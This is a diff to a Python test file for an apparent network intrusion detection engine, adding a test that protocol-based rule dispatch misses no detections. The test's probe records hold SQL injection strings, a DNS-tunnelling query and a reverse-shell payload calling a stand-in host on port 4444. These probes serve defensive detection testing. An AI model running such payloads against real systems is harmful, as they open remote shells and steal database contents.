@@ -51,7 +51,6 @@ class TestRuleGovernanceInvariants(unittest.TestCase):
 
     def test_semantic_rule_lifecycle_governance(self):
         """Rules must adhere to semantic lifecycle governance: valid versioning and state pruning."""
-        import re
         for rule in self.engine.rules:
             with self.subTest(rule=rule.name):
                 # Version must follow semantic number formatting (e.g. 1.0, 1.12)
@@ -119,7 +118,6 @@ class TestRuleGovernanceInvariants(unittest.TestCase):
 
     def test_finite_timestamp_drift_protection(self):
         """Rules must reject non-finite (NaN, inf) or negative timestamps without state corruption."""
-        import math
         bad_timestamps = [float("nan"), float("inf"), float("-inf"), -1.0, -999999.0]
         base_rec = {
             "type": "IP", "protocol": "TCP",
@@ -156,6 +154,44 @@ class TestRuleGovernanceInvariants(unittest.TestCase):
                         rule.check(rec)
                     except Exception as exc:
                         self.fail(f"Rule {rule.name}.check() crashed on malformed record {rec}: {exc}")
+
+    def test_rules_by_proto_completeness_and_no_missed_detections(self):
+        """
+        Verify _rules_by_proto omits no eligible rule for any protocol/type,
+        falls back to all rules on unknown protocols, and excludes UdpScanRule from TCP.
+        """
+        from engine.rules import UdpScanRule, IpFragmentAnomalyRule, BlocklistRule, PayloadRule, DataExfiltrationRule
+
+        tcp_rules = self.engine._rules_by_proto["TCP"]
+        self.assertFalse(
+            any(isinstance(r, UdpScanRule) for r in tcp_rules),
+            "UdpScanRule must not be dispatched on TCP packets",
+        )
+        for proto_key in ("TCP", "UDP", "ICMP", "ICMPV6"):
+            cls_set = {type(r) for r in self.engine._rules_by_proto[proto_key]}
+            for req in (BlocklistRule, PayloadRule, DataExfiltrationRule, IpFragmentAnomalyRule):
+                self.assertIn(req, cls_set, f"{req.__name__} missing from _rules_by_proto[{proto_key}]")
+
+        # Attack probes that must NEVER be missed regardless of _rules_by_proto optimization
+        probes = [
+            {"type": "IP", "protocol": "TCP", "src_ip": "10.0.0.5", "dst_ip": "10.0.0.1", "src_port": 1234, "dst_port": 80, "payload": b"' OR 1=1--", "timestamp": 500.0},
+            {"type": "IP", "protocol": "tcp", "src_ip": "10.0.0.5", "dst_ip": "10.0.0.1", "src_port": 1234, "dst_port": 80, "payload": b"' OR 1=1--", "timestamp": 501.0},
+            {"type": "IP", "protocol": "UDP", "src_ip": "10.0.0.5", "dst_ip": "8.8.8.8", "src_port": 4000, "dst_port": 53, "dns_query": "a" * 64 + ".tunnel.example.net", "timestamp": 502.0},
+            {"type": "IP", "protocol": "ICMP", "src_ip": "10.0.0.5", "dst_ip": "10.0.0.1", "icmp_type": 8, "icmp_code": 0, "payload": b"/bin/sh -i >& /dev/tcp/1.2.3.4/4444", "payload_len": 35, "timestamp": 503.0},
+            {"type": "IP", "protocol": "47", "src_ip": "10.0.0.5", "dst_ip": "10.0.0.1", "payload": b"UNION SELECT password FROM users", "timestamp": 504.0},
+            {"type": "IP", "protocol": "UDP", "src_ip": "10.0.0.5", "dst_ip": "10.0.0.1", "ip_fragmented": True, "ip_fragment_id": 999, "ip_fragment_offset": 0, "ip_more_fragments": True, "ip_fragment_data_len": 4, "timestamp": 505.0},
+        ]
+        for rec in probes:
+            raw_proto = rec.get("protocol")
+            p_key = raw_proto.upper() if isinstance(raw_proto, str) else raw_proto
+            selected = set(id(r) for r in self.engine._rules_by_proto.get(p_key, self.engine.rules))
+            for rule in self.engine.rules:
+                if id(rule) not in selected:
+                    # Any rule excluded by _rules_by_proto MUST return None for this record
+                    self.assertIsNone(
+                        rule.check(rec),
+                        f"Rule {rule.name} fired on {rec.get('protocol')} probe but was excluded from _rules_by_proto!",
+                    )
 
 
 if __name__ == "__main__":
